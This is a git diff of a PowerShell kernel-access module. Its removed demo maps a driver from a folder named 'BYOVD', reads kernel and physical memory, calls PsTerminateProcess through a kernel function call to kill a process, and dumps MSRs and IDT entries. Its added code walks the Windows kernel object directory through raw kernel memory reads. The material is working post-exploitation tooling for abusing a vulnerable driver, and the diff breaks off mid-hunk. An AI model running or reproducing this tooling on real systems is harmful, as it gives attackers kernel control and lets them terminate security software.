@@ -1,292 +1,6 @@
 using namespace System.Management.Automation
 using namespace System.Runtime.InteropServices
 
-# Demo Code with lot of samples
-<#
-$psTerminate  = Resolve-SymbolRva -FunctionName PsTerminateProcess
-$ntMod = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
-$ntVA  = [Int64]$ntMod.ImageBase
-
-Write-Host ("  [+] ntoskrnl.exe   : VA 0x{0:X16} (Size: 0x{1:X})" -f $ntVA, $ntMod.ImageSize)
-
-# ---------------------------------------------------------------------------
-# Driver Map using Invoke, Read, Write
-# ---------------------------------------------------------------------------
- 
-Map-Driver `
-    -handle $hFile `
-    -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" `
-    -DriverName AdvCare `
-    -DeviceName AdvCare `
-    -DevicePrefix Device
-
-# ---------------------------------------------------------------------------
-# Read first 8 bytes from kernel VA using Read-KernelVaToUserAlloc
-# ---------------------------------------------------------------------------
-
-$vaRead = Read-KernelVaToUserAlloc -Handle $hFile -TargetVA $ntVA -Size 8
-if ($vaRead.AllocatedUserPtr -ne [IntPtr]::Zero) {
-    try {
-        $bytesFromVA = New-Object Byte[] 8
-        [Marshal]::Copy($vaRead.AllocatedUserPtr, $bytesFromVA, 0, 8)
-        $sigVA = [System.Text.Encoding]::ASCII.GetString($bytesFromVA, 0, 2)
-
-        Write-Host ("  [+] VA Read        : Sig '{0}' | Bytes [{1}]" -f $sigVA, ($bytesFromVA -join ', '))
-    } finally { }
-}
-
-# ---------------------------------------------------------------------------
-# Translate kernel VA to physical address and map into user space
-# ---------------------------------------------------------------------------
-
-$paInfo = Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntVA
-if ($paInfo.PhysicalAddress -ne 0) {
-    $mapRes = Map-PhysicalMemoryView `
-        -Handle          $hFile `
-        -PhysicalAddress ([Int64]$paInfo.PhysicalAddress) `
-        -Size            4096
-
-    Write-Host ("  [+] Map PA->UserVA : PA 0x{0:X} -> VA 0x{1:X16} | {2}" -f `
-        $paInfo.PhysicalAddress, $mapRes.MappedUserAddress.ToInt64(), $mapRes.Status.NTSTATUS)
-
-    if ($mapRes.MappedUserAddress -ne [IntPtr]::Zero) {
-        try {
-            $sigMap = [Marshal]::PtrToStringAnsi($mapRes.MappedUserAddress, 2)
-            $magic  = [Marshal]::ReadInt16($mapRes.MappedUserAddress)
-
-            Write-Host ("  [+] Mapped View    : Sig '{0}' | Magic 0x{1:X4}" -f $sigMap, $magic)
-        }
-        finally {
-            # 3. Always unmap the user view when finished
-            $unmapRes = Unmap-PhysicalMemoryView -Handle $hFile -MappedUserAddress $mapRes.MappedUserAddress
-            Write-Host ("  [-] Unmapped View  : {0}" -f $unmapRes.Status.NTSTATUS)
-        }
-    }
-}
-
-# ---------------------------------------------------------------------------
-# Resolve EPROCESS and invoke PsTerminateProcess on a test Notepad process
-# ---------------------------------------------------------------------------
-
-$ntBase = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
-$proc   = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
-$eProc  = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
-
-if ($ntBase -ne 0 -and $eProc -ne 0) {
-    $funcVA  = [Int64]$ntBase + [Int64]$psTerminate
-    $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
-    Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
-}
-
-# ---------------------------------------------------------------------------
-# Read Process Memory using API & PA Mapper
-# ---------------------------------------------------------------------------
-
-$testVal  = Set-IntPtr -Size 8 -InitialValue 8 -ValueType long
-$va       = [Int64]$testVal.ToInt64()
-
-# 1. Read via process memory walker
-$procBytes = (Read-ProcessMemory -Handle $hFile -ProcessId $PID -TargetAddress $va -Size 8).Bytes
-$vaValue   = [System.BitConverter]::ToInt64($procBytes, 0)
-
-# 2. Translate VA -> PA and read physical memory
-$paInfo    = Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $va -ProcessId $PID
-$paBytes   = (Read-PhysicalMemory -Handle $hFile -PhysicalAddress ([Int64]$paInfo.PhysicalAddress) -Size 8 -CacheType Cached).Bytes
-$paValue   = [System.BitConverter]::ToInt64($paBytes, 0)
-
-# 3. Walk page tables and read value from resolved PA
-$ptInfo    = Resolve-PageTableWalk -Handle $hFile -VA64 $va -ProcessID $PID
-$ptBytes   = (Read-PhysicalMemory -Handle $hFile -PhysicalAddress ([Int64]$ptInfo.PhysicalAddress) -Size 8 -CacheType Cached).Bytes
-$ptValue   = [System.BitConverter]::ToInt64($ptBytes, 0)
-
-Write-Host ("  [+] Read VA / PA   : VA 0x{0:X16} = {1} | PA 0x{2:X} = {3}" -f $va, $vaValue, $paInfo.PhysicalAddress, $paValue)
-Write-Host ("  [+] Page Walk      : CR3 0x{0:X} | Page {1} | PA 0x{2:X} = {3}" -f $ptInfo.CR3, $ptInfo.PageSize, $ptInfo.PhysicalAddress, $ptValue)
-Write-Host
-
-# ---------------------------------------------------------------------------
-# Cpu Msr Test
-# ---------------------------------------------------------------------------
-
-function Fmt($val) { '0x' + ([Int64]$val).ToString('X16') }
-
-# Vendor String (leaf 0)
-$leaf0 = Invoke-Cpuid -Handle $hFile -FunctionId 0
-$maxLeaf = $leaf0.EAX
-
-$vendorBytes = [byte[]]::new(12)
-[BitConverter]::GetBytes([Int32]$leaf0.EBX).CopyTo($vendorBytes, 0)
-[BitConverter]::GetBytes([Int32]$leaf0.EDX).CopyTo($vendorBytes, 4)
-[BitConverter]::GetBytes([Int32]$leaf0.ECX).CopyTo($vendorBytes, 8)
-$vendor = [Text.Encoding]::ASCII.GetString($vendorBytes)
-
-# Brand String (leaves 0x80000002..0x80000004)
-$brandBytes = [byte[]]::new(48)
-for ($i = 0; $i -lt 3; $i++) {
-    $leaf = Invoke-Cpuid -Handle $hFile -FunctionId (0x80000002 + $i)
-    [BitConverter]::GetBytes([Int32]$leaf.EAX).CopyTo($brandBytes, $i * 16 + 0)
-    [BitConverter]::GetBytes([Int32]$leaf.EBX).CopyTo($brandBytes, $i * 16 + 4)
-    [BitConverter]::GetBytes([Int32]$leaf.ECX).CopyTo($brandBytes, $i * 16 + 8)
-    [BitConverter]::GetBytes([Int32]$leaf.EDX).CopyTo($brandBytes, $i * 16 + 12)
-}
-$brand = [Text.Encoding]::ASCII.GetString($brandBytes).Trim("`0").Trim()
-
-# Signature (leaf 1) Family / Model / Stepping
-$leaf1   = Invoke-Cpuid -Handle $hFile -FunctionId 1
-$eax     = [Int32]$leaf1.EAX
-$stepping = $eax -band 0xF
-$baseModel  = ($eax -shr 4) -band 0xF
-$baseFamily = ($eax -shr 8) -band 0xF
-$extModel   = ($eax -shr 16) -band 0xF
-$extFamily  = ($eax -shr 20) -band 0xFF
-
-$family = if ($baseFamily -eq 0xF) { $baseFamily + $extFamily } else { $baseFamily }
-$model  = if ($baseFamily -in @(0x6, 0xF)) { ($extModel -shl 4) + $baseModel } else { $baseModel }
-
-# Feature Flags (leaf 1)
-$edx = [Int32]$leaf1.EDX
-$ecx = [Int32]$leaf1.ECX
-$features = @()
-if ($edx -band (1 -shl 25)) { $features += 'SSE' }
-if ($edx -band (1 -shl 26)) { $features += 'SSE2' }
-if ($ecx -band (1 -shl  0)) { $features += 'SSE3' }
-if ($ecx -band (1 -shl  9)) { $features += 'SSSE3' }
-if ($ecx -band (1 -shl 19)) { $features += 'SSE4.1' }
-if ($ecx -band (1 -shl 20)) { $features += 'SSE4.2' }
-if ($ecx -band (1 -shl 28)) { $features += 'AVX' }
-if ($ecx -band (1 -shl 25)) { $features += 'AES-NI' }
-if ($ecx -band (1 -shl  5)) { $features += 'VMX' }
-if ($edx -band (1 -shl  4)) { $features += 'TSC' }
-if ($edx -band (1 -shl 23)) { $features += 'MMX' }
-
-# Extended Features (leaf 7, sub-leaf 0)
-$leaf7 = Invoke-Cpuid -Handle $hFile -FunctionId 7 -SubFunctionId 0
-$ebx7  = [Int32]$leaf7.EBX
-if ($ebx7 -band (1 -shl  5)) { $features += 'AVX2' }
-if ($ebx7 -band (1 -shl 16)) { $features += 'AVX-512F' }
-
-# Core / Thread Count (leaf 1)
-$logicalPerPkg = ($leaf1.EBX -shr 16) -band 0xFF
-
-
-# Print
-Write-Host
-Write-Host "  [+] CPU Vendor     : $vendor"
-Write-Host "  [+] CPU Brand      : $brand"
-Write-Host "  [+] Family/Model   : Family $family, Model $model, Stepping $stepping"
-Write-Host "  [+] Max CPUID Leaf : 0x$($maxLeaf.ToString('X'))"
-Write-Host "  [+] Logical CPUs   : $logicalPerPkg (per package)"
-Write-Host "  [+] Features       : $($features -join ', ')"
-Write-Host
-
-Write-Host "`n=== CPU System Table MSRs ===" -ForegroundColor Cyan
-
-$lstar = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082
-Write-Host "[+] LSTAR (SYSCALL RIP)    : $(Fmt $lstar.Value)"
-
-$star  = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000081
-Write-Host "[+] STAR  (SYSCALL CS/SS)  : $(Fmt $star.Value)"
-
-$cstar = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000083
-Write-Host "[+] CSTAR (SYSCALL32 RIP)  : $(Fmt $cstar.Value)"
-
-$sfmask = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000084
-Write-Host "[+] FMASK (SYSCALL RFLAGS) : $(Fmt $sfmask.Value)"
-
-$gsBase  = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101
-Write-Host "`n[+] GS_BASE (kernel KPCR)  : $(Fmt $gsBase.Value)"
-
-$kgsBase = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000102
-Write-Host "[+] KERNEL_GS_BASE (swap)  : $(Fmt $kgsBase.Value)"
-
-$fsBase  = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000100
-Write-Host "[+] FS_BASE                : $(Fmt $fsBase.Value)"
-
-$sysCs  = Read-CpuMsr -Handle $hFile -MsrIndex 0x174
-$sysEsp = Read-CpuMsr -Handle $hFile -MsrIndex 0x175
-$sysEip = Read-CpuMsr -Handle $hFile -MsrIndex 0x176
-Write-Host "`n[+] SYSENTER_CS            : $(Fmt $sysCs.Value)"
-Write-Host "[+] SYSENTER_ESP           : $(Fmt $sysEsp.Value)"
-Write-Host "[+] SYSENTER_EIP           : $(Fmt $sysEip.Value)"
-
-$efer = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000080
-Write-Host "`n[+] EFER                   : $(Fmt $efer.Value)"
-Write-Host "    SYSCALL (SCE)          : $($efer.Value -band 1)"
-Write-Host "    Long Mode (LME)        : $(($efer.Value -shr 8) -band 1)"
-Write-Host "    Long Mode Active       : $(($efer.Value -shr 10) -band 1)"
-Write-Host "    NX Enable              : $(($efer.Value -shr 11) -band 1)"
-
-# 1. Get KPCR from GS_BASE
-$gs = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101
-Write-Host "[+] KPCR (GS_BASE): $(Fmt $gs.Value)"
-
-# 2. Read IdtBase from KPCR+0x38
-$idtResult = Read-KernelVaToUserAlloc -Handle $hFile -TargetVA ([IntPtr]::Add($gs.Value, 0x38)) -Size 8
-$idtBase = [Int64][Marshal]::ReadInt64($idtResult.AllocatedUserPtr, 0)
-Write-Host "[+] IDT Base      : $(Fmt $idtBase)`n"
-
-# 3. Also read GDT and TSS while we're here
-$gdtResult = Read-KernelVaToUserAlloc -Handle $hFile -TargetVA ([IntPtr]::Add($gs.Value, 0x40)) -Size 8
-$gdtBase = [Int64][Marshal]::ReadInt64($gdtResult.AllocatedUserPtr, 0)
-Write-Host "[+] GDT Base      : $(Fmt $gdtBase)"
-
-$tssResult = Read-KernelVaToUserAlloc -Handle $hFile -TargetVA ([IntPtr]::Add($gs.Value, 0x48)) -Size 8
-$tssBase = [Int64][Marshal]::ReadInt64($tssResult.AllocatedUserPtr, 0)
-Write-Host "[+] TSS Base      : $(Fmt $tssBase)`n"
-
-# 4. Parse IDT entries (each = 16 bytes)
-$names = @{
-    0x00 = '#DE Divide Error'
-    0x01 = '#DB Debug'
-    0x02 = 'NMI'
-    0x03 = '#BP Breakpoint'
-    0x04 = '#OF Overflow'
-    0x05 = '#BR Bound Range'
-    0x06 = '#UD Invalid Opcode'
-    0x07 = '#NM Device N/A'
-    0x08 = '#DF Double Fault'
-    0x0A = '#TS Invalid TSS'
-    0x0B = '#NP Segment Not Present'
-    0x0C = '#SS Stack Fault'
-    0x0D = '#GP General Protection'
-    0x0E = '#PF Page Fault'
-    0x12 = '#MC Machine Check'
-    0x2C = 'Assertion'
-    0x2F = 'Spurious Int'
-}
-
-# Read first 48 IDT entries (48 * 16 = 768 bytes)
-$count = 48
-$idtData = Read-KernelVaToUserAlloc -Handle $hFile -TargetVA $idtBase -Size ($count * 16)
-
-Write-Host "=== IDT Entries ===" -ForegroundColor Cyan
-Write-Host ("{0,-6} {1,-28} {2,-20} {3}" -f "Vec", "Name", "Handler", "IST")
-Write-Host ("-" * 70)
-
-for ($i = 0; $i -lt $count; $i++) {
-    $off = $i * 16
-    $lo   = [Int32][Marshal]::ReadInt16($idtData.AllocatedUserPtr, $off) -band 0xFFFF
-    $sel  = [Int32][Marshal]::ReadInt16($idtData.AllocatedUserPtr, $off + 2) -band 0xFFFF
-    $ist  = [Marshal]::ReadByte($idtData.AllocatedUserPtr, $off + 4) -band 0x7
-    $mid  = [Int32][Marshal]::ReadInt16($idtData.AllocatedUserPtr, $off + 6) -band 0xFFFF
-    $hi   = [Int64][Int32][Marshal]::ReadInt32($idtData.AllocatedUserPtr, $off + 8)
-
-    $handler = ($hi -shl 32) -bor ($mid -shl 16) -bor $lo
-
-    $name = if ($names.ContainsKey($i)) { $names[$i] } else { "-" }
-
-    if ($handler -ne 0) {
-        $istStr = if ($ist -gt 0) { "IST$ist" } else { "-" }
-        Write-Host ("{0,-6} {1,-28} {2,-20} {3}" -f "0x$($i.ToString('X2'))", $name, (Fmt $handler), $istStr)
-    }
-}
-
-foreach ($ptr in @($idtResult, $gdtResult, $tssResult, $idtData)) {
-    if ($ptr -and $ptr.AllocatedUserPtr -ne [IntPtr]::Zero) {
-        Release-IntPtr $ptr.AllocatedUserPtr -Method NtHandle
-    }
-}
-#>
-
 #region Init
 try {
     $Module = [AppDomain]::CurrentDomain.GetAssemblies() | ? { $_.ManifestModule.ScopeName -eq "KHApi" } | select -Last 1
@@ -3830,6 +3544,385 @@ function Enum-Callback {
     }
 }
 #endregion Callback Enumeration
+#region ObjectDirectory
+function Invoke-VARead {
+    param(
+        [Parameter(Mandatory)][IntPtr]$Handle,
+        [Parameter(Mandatory)][Int64]$VA,
+        [int]$BlockSize = 8,
+        [switch]$AsLong
+    )
+    Assert-KernelHandle $Handle
+    if ($VA -ge 0L) { return $null }
+
+    $readSize = if ($AsLong) { 8 } else { $BlockSize }
+    if ($readSize -le 0) { return $null }
+
+    $res = Read-KernelVaToUserAlloc -Handle $Handle -TargetVA $VA -Size $readSize
+    if ($null -eq $res -or -not $res.Status.Success -or $res.AllocatedUserPtr -eq [IntPtr]::Zero) {
+        return $null
+    }
+
+    try {
+        if ($AsLong) {
+            return [Int64][Marshal]::ReadInt64($res.AllocatedUserPtr, 0)
+        }
+        $bytes = New-Object byte[] $readSize
+        [Marshal]::Copy($res.AllocatedUserPtr, $bytes, 0, $readSize)
+        return $bytes
+    }
+    catch {
+        return $null
+    }
+    finally {
+        Release-IntPtr -handle $res.AllocatedUserPtr -Method NtHandle
+    }
+}
+function Parse-DriverFromDevice {
+    [CmdletBinding()]
+    param (
+        [Parameter(Mandatory)]
+        [IntPtr]$Handle,
+
+        [Parameter(Mandatory)]
+        [long]$DeviceBodyAddress,
+
+        [long]$PreReadDriverObjectVA = 0
+    )
+
+    Assert-KernelHandle $Handle
+
+    if ($PreReadDriverObjectVA -ne 0) {
+        $DriverObjectVA = $PreReadDriverObjectVA
+    }
+    else {
+        $DevHead = Invoke-VARead -Handle $Handle -VA $DeviceBodyAddress -BlockSize 0x10
+        if ($null -eq $DevHead) { return $null }
+        $DriverObjectVA = [BitConverter]::ToInt64($DevHead, 0x08)
+    }
+
+    $IsValidDriverPointer = ($DriverObjectVA -ne 0L -and $DriverObjectVA -lt 0L)
+
+    if ($IsValidDriverPointer -and $script:DriverCache.ContainsKey($DriverObjectVA)) {
+        $script:DriverCacheHits++
+        return $script:DriverCache[$DriverObjectVA]
+    }
+
+    $DriverPath  = $null
+    $ResolvedVia = $null
+
+    if ($IsValidDriverPointer) {
+        $DriverObjBuf = Invoke-VARead -Handle $Handle -VA $DriverObjectVA -BlockSize 0x50
+        if ($null -ne $DriverObjBuf) {
+            $DriverSectionVA   = [BitConverter]::ToInt64($DriverObjBuf, 0x28)
+            $DriverExtensionVA = [BitConverter]::ToInt64($DriverObjBuf, 0x30)
+
+            if ($DriverSectionVA -ne 0L) {
+                $NamesBlk = Invoke-VARead -Handle $Handle -VA ($DriverSectionVA + 0x48) -BlockSize 0x20
+                if ($null -ne $NamesBlk) {
+                    $fLen = [BitConverter]::ToUInt16($NamesBlk, 0)
+                    $fBuf = [BitConverter]::ToInt64($NamesBlk, 8)
+                    if ($fBuf -ne 0L -and $fLen -gt 0 -and $fLen -lt 1024) {
+                        $raw = Invoke-VARead -Handle $Handle -VA $fBuf -BlockSize $fLen
+                        if ($null -ne $raw) {
+                            try { $DriverPath = [Text.Encoding]::Unicode.GetString($raw); $ResolvedVia = 'FullDllName' }
+                            catch {}
+                        }
+                    }
+
+                    if ([string]::IsNullOrEmpty($DriverPath)) {
+                        $bLen = [BitConverter]::ToUInt16($NamesBlk, 0x10)
+                        $bBuf = [BitConverter]::ToInt64($NamesBlk, 0x18)
+                        if ($bBuf -ne 0L -and $bLen -gt 0 -and $bLen -lt 1024) {
+                            $raw = Invoke-VARead -Handle $Handle -VA $bBuf -BlockSize $bLen
+                            if ($null -ne $raw) {
+                                try { $DriverPath = [Text.Encoding]::Unicode.GetString($raw); $ResolvedVia = 'BaseDllName' }
+                                catch {}
+                            }
+                        }
+                    }
+                }
+            }
+
+            if ([string]::IsNullOrEmpty($DriverPath)) {
+                $dnLen = [BitConverter]::ToUInt16($DriverObjBuf, 0x38)
+                $dnBuf = [BitConverter]::ToInt64($DriverObjBuf, 0x40)
+                if ($dnBuf -ne 0L -and $dnLen -gt 0 -and $dnLen -lt 1024) {
+                    $raw = Invoke-VARead -Handle $Handle -VA $dnBuf -BlockSize $dnLen
+                    if ($null -ne $raw) {
+                        try { $DriverPath = [Text.Encoding]::Unicode.GetString($raw); $ResolvedVia = 'DriverName' }
+                        catch {}
+                    }
+                }
+            }
+
+            if ([string]::IsNullOrEmpty($DriverPath) -and $DriverExtensionVA -ne 0L) {
+                $svcBlk = Invoke-VARead -Handle $Handle -VA ($DriverExtensionVA + 0x18) -BlockSize 16
+                if ($null -ne $svcBlk) {
+                    $sLen = [BitConverter]::ToUInt16($svcBlk, 0)
+                    $sBuf = [BitConverter]::ToInt64($svcBlk, 8)
+                    if ($sBuf -ne 0L -and $sLen -gt 0 -and $sLen -lt 1024) {
+                        $raw = Invoke-VARead -Handle $Handle -VA $sBuf -BlockSize $sLen
+                        if ($null -ne $raw) {
+                            try {
+                                $svc = [Text.Encoding]::Unicode.GetString($raw)
+                                $DriverPath  = "-> SymLink: $svc"
+                                $ResolvedVia = 'ServiceKeyName'
+                            }
+                            catch {}
+                        }
+                    }
+                }
+            }
+
+            Write-Verbose ("DriverObject=0x{0:X} Section=0x{1:X} Extension=0x{2:X} ResolvedVia={3}" -f `
+                $DriverObjectVA, $DriverSectionVA, $DriverExtensionVA, $(if ($ResolvedVia) { $ResolvedVia } else { '<none>' }))
+        }
+    }
+
+    if (-not $IsValidDriverPointer -or [string]::IsNullOrEmpty($DriverPath)) {
+        $lnkBlk = Invoke-VARead -Handle $Handle -VA ($DeviceBodyAddress + 0x08) -BlockSize 16
+        if ($null -ne $lnkBlk) {
+            $lLen = [BitConverter]::ToUInt16($lnkBlk, 0)
+            $lBuf = [BitConverter]::ToInt64($lnkBlk, 8)
+            if ($lBuf -ne 0L -and $lLen -gt 0 -and $lLen -lt 1024) {
+                $raw = Invoke-VARead -Handle $Handle -VA $lBuf -BlockSize $lLen
+                if ($null -ne $raw) {
+                    try {
+                        $TargetPath = [Text.Encoding]::Unicode.GetString($raw)
+                        $lastSlash  = $TargetPath.LastIndexOf('\')
+                        $TargetName = if ($lastSlash -ge 0) { $TargetPath.Substring($lastSlash + 1) } else { $TargetPath }
+                        return @{
+                            Address  = $DeviceBodyAddress
+                            Name     = "-> SymLink: $TargetName"
+                            FullName = "-> SymLink: $TargetPath"
+                        }
+                    }
+                    catch {}
+                }
+            }
+        }
+    }
+
+    if ([string]::IsNullOrEmpty($DriverPath)) {
+        $DriverPath = "<Unknown Path>"
+    }
+
+    $lastSlash  = $DriverPath.LastIndexOf('\')
+    $DriverName = if ($lastSlash -ge 0) { $DriverPath.Substring($lastSlash + 1) } else { $DriverPath }
+
+    $result = @{
+        Address  = $DriverObjectVA
+        Name     = $DriverName
+        FullName = $DriverPath
+    }
+
+    if ($IsValidDriverPointer) {
+        $script:DriverCache[$DriverObjectVA] = $result
+    }
+
+    return $result
+}
+function Parse-ObjectDirectory {
+    param(
+        [Parameter(Mandatory)]
+        [IntPtr]$Handle,
+
+        [long]$DirAddress = 0,
+        [string]$ParentPath = "\",
+        [int]$IndentLevel = 0,
+        [switch]$AsObject,
+        [string]$FilterPath
+    )
+
+    Assert-KernelHandle $Handle
+
+    if ($IndentLevel -eq 0) {
+        $script:VisitedDirectories = [System.Collections.Generic.HashSet[long]]::new()
+        $script:DriverCache        = @{}
+        $script:DriverCacheHits    = 0
+
+        $script:KnownDirs = [System.Collections.Generic.HashSet[string]]::new(
+            [string[]]@("\Device", "\Driver", "\GLOBAL??", "\REGISTRY", "\ObjectTypes", "\Security", "\Callback", "\Sessions"),
+            [System.StringComparer]::OrdinalIgnoreCase
+        )
+
+        $ntMod      = Get-KernelModuleInfo -Handle $Handle -ModuleName 'ntoskrnl.exe'
+        $KernelBase = [Int64]$ntMod.ImageBase
+        $ObpRootRva = [Int64](Resolve-SymbolRva -BinaryPath "C:\Windows\System32\ntoskrnl.exe" -FunctionName "ObpRootDirectoryObject")
+
+        $RootDirectoryAddress = Invoke-VARead -Handle $Handle -VA ($KernelBase + $ObpRootRva) -AsLong
+        if ($null -eq $RootDirectoryAddress -or $RootDirectoryAddress -eq 0L) {
+            Write-Error "Could not read Root Directory address!"
+            return
+        }
+        $DirAddress = $RootDirectoryAddress
+    }
+
+    if ($script:VisitedDirectories.Contains($DirAddress)) {
+        return
+    }
+    $script:VisitedDirectories.Add($DirAddress) | Out-Null
+
+    $Indent         = "  " * $IndentLevel
+    $CollectedItems = [System.Collections.Generic.List[PSCustomObject]]::new()
+    $IsDeviceParent = ($ParentPath -eq "\Device")
+
+    $DirectoryBucketsBytes = Invoke-VARead -Handle $Handle -VA $DirAddress -BlockSize 296
+    if ($null -eq $DirectoryBucketsBytes) {
+        return
+    }
+
+    for ($BucketIndex = 0; $BucketIndex -lt 37; $BucketIndex++) {
+        $EntryAddress = [BitConverter]::ToInt64($DirectoryBucketsBytes, ($BucketIndex * 8))
+        if ($EntryAddress -eq 0L) { continue }
+
+        $ChainTracker = [System.Collections.Generic.HashSet[long]]::new()
+
+        while ($EntryAddress -ne 0L) {
+            if ($ChainTracker.Contains($EntryAddress)) {
+                if (-not $AsObject) {
+                    Write-Host ("{0,-8} | [LOOP DETECTED] Entry 0x{1:X16} pointed back to itself! Breaking." -f $BucketIndex, $EntryAddress) -ForegroundColor DarkYellow
+                }
+                break
+            }
+            $ChainTracker.Add($EntryAddress) | Out-Null
+
+            $EntryBytes = Invoke-VARead -Handle $Handle -VA $EntryAddress -BlockSize 16
+            if ($null -eq $EntryBytes) {
+                if (-not $AsObject) {
+                    Write-Host ("{0,-8} | [FAULT] Read failed at Entry 0x{1:X16}" -f $BucketIndex, $EntryAddress) -ForegroundColor Red
+                }
+                break
+            }
+
+            $ChainLink      = [BitConverter]::ToInt64($EntryBytes, 0)
+            $ObjectBody     = [BitConverter]::ToInt64($EntryBytes, 8)
+            $ObjectHeaderVA = $ObjectBody - 0x30
+
+            $BulkStartVA = $ObjectHeaderVA - 0x40
+            $BulkBytes   = Invoke-VARead -Handle $Handle -VA $BulkStartVA -BlockSize 0x80
+
+            if ($null -eq $BulkBytes) {
+                $HexEntry = "0x{0:X16}" -f $EntryAddress
+                $HexBody  = "0x{0:X16}" -f $ObjectBody
+                if (-not $AsObject) {
+                    Write-Host ("{0,-8} | {1,-18} | {2,-18} | {3}" -f $BucketIndex, $HexEntry, $HexBody, ($Indent + "<Page Fault / Unreadable Header>")) -ForegroundColor Red
+                }
+                $EntryAddress = $ChainLink
+                continue
+            }
+
+            $InfoMask   = $BulkBytes[0x5B]
+            $ObjectName = ""
+            $Offset     = 0
+            if (($InfoMask -band 0x01) -ne 0) { $Offset += 0x20 }
+
+            if (($InfoMask -band 0x02) -ne 0) {
+                $Offset += 0x20
+                $NameInfoBufferIndex = 0x40 - $Offset
+                $NameLength   = [BitConverter]::ToUInt16($BulkBytes, $NameInfoBufferIndex + 8)
+                $NameBufferVA = [BitConverter]::ToInt64($BulkBytes, $NameInfoBufferIndex + 16)
+
+                if ($NameBufferVA -ne 0L -and $NameLength -gt 0) {
+                    $ReadLength  = [System.Math]::Min($NameLength, 512)
+                    $StringBytes = Invoke-VARead -Handle $Handle -VA $NameBufferVA -BlockSize $ReadLength
+                    if ($null -ne $StringBytes) {
+                        $ObjectName = [System.Text.Encoding]::Unicode.GetString($StringBytes)
+                    }
+                    else {
+                        $ObjectName = "<Unreadable Name Buffer>"
+                    }
+                }
+                else {
+                    $ObjectName = "<Unnamed>"
+                }
+            }
+            else {
+                $ObjectName = "<No NameInfo>"
+            }
+
+            $CurrentPath = if ($ParentPath -eq "\") { "\$ObjectName" } else { "$ParentPath\$ObjectName" }
+
+            $MatchesFilter = $true
+            if ($FilterPath) {
+                $MatchesFilter = $CurrentPath.StartsWith($FilterPath, [System.StringComparison]::OrdinalIgnoreCase) -or
+                                 $FilterPath.StartsWith($CurrentPath, [System.StringComparison]::OrdinalIgnoreCase)
+            }
+
+            if (-not $MatchesFilter) {
+                $EntryAddress = $ChainLink
+                continue
+            }
+
+            $HexEntry = "0x{0:X16}" -f $EntryAddress
+            $HexBody  = "0x{0:X16}" -f $ObjectBody
+
+            $IsDirectory = ($script:KnownDirs.Contains($CurrentPath) -and $CurrentPath -ne "\REGISTRY") -or
+                           ($ObjectName -eq "Sessions")
+
+            $PreDriverObjVA = 0L
+            if ($IsDeviceParent -and $BulkBytes.Length -ge 0x80) {
+                $PreDriverObjVA = [BitConverter]::ToInt64($BulkBytes, 0x78)
+            }
+
+            if ($AsObject) {
+                $Item = [PSCustomObject]@{
+                    BucketIndex   = $BucketIndex
+                    EntryAddress  = $HexEntry
+                    BodyAddress   = $HexBody
+                    Name          = $ObjectName
+                    FullPath      = $CurrentPath
+                    Type          = if ($IsDirectory) { "Directory" } else { "Object" }
+                    DriverDetails = $null
+                    Children      = $null
+                }
+
+                if ($IsDeviceParent) {
+                    $Item.DriverDetails = Parse-DriverFromDevice -Handle $Handle -DeviceBodyAddress $ObjectBody -PreReadDriverObjectVA $PreDriverObjVA
+                }
+
+                if ($IsDirectory) {
+                    $Item.Children = Parse-ObjectDirectory -Handle $Handle -DirAddress $ObjectBody -ParentPath $CurrentPath -IndentLevel ($IndentLevel + 1) -AsObject -FilterPath $FilterPath
+                }
+
+                $CollectedItems.Add($Item)
+            }
+            else {
+                if ($IsDirectory) {
+                    Write-Host ("{0,-2} | {1,-18} | {2,-18} | {3}" -f $BucketIndex, $HexEntry, $HexBody, ($Indent + $CurrentPath + " [DIR]")) -ForegroundColor Cyan
+                    Parse-ObjectDirectory -Handle $Handle -DirAddress $ObjectBody -ParentPath $CurrentPath -IndentLevel ($IndentLevel + 1) -FilterPath $FilterPath
+                }
+                else {
+                    if ($IsDeviceParent) {
+                        $DriverInfo = Parse-DriverFromDevice -Handle $Handle -DeviceBodyAddress $ObjectBody -PreReadDriverObjectVA $PreDriverObjVA
+                        if ($null -ne $DriverInfo) {
+                            $DriverOutput = " -> Driver: $($DriverInfo.Name), $($DriverInfo.FullName)"
+                            Write-Host ("{0,-2} | {1,-18} | {2,-18} | {3}" -f $BucketIndex, $HexEntry, $HexBody, ($Indent + $CurrentPath + $DriverOutput)) -ForegroundColor Green
+                        }
+                        else {
+                            Write-Host ("{0,-2} | {1,-18} | {2,-18} | {3}" -f $BucketIndex, $HexEntry, $HexBody, ($Indent + $CurrentPath)) -ForegroundColor Yellow
+                        }
+                    }
+                    else {
+                        Write-Host ("{0,-2} | {1,-18} | {2,-18} | {3}" -f $BucketIndex, $HexEntry, $HexBody, ($Indent + $CurrentPath)) -ForegroundColor Yellow
+                    }
+                }
+            }
+
+            $EntryAddress = $ChainLink
+        }
+    }
+
+    if ($IndentLevel -eq 0) {
+        Write-Verbose "Driver cache: $($script:DriverCache.Count) unique drivers resolved, $($script:DriverCacheHits) cache hits avoided"
+    }
+
+    if ($AsObject) {
+        return $CollectedItems.ToArray()
+    }
+}
+#endregion
 #region Firmware
 if (-not ([System.Management.Automation.PSTypeName]'Fw').Type) {
 Add-Type -TypeDefinition @'
@@ -4916,10 +5009,42 @@ try {
     # Enum-Callback -Handle $hFile -Type Process
 
     # Bind Kernel Address to user
-    [Int64]$TargetVA = (Get-NtBuildNumber).VA
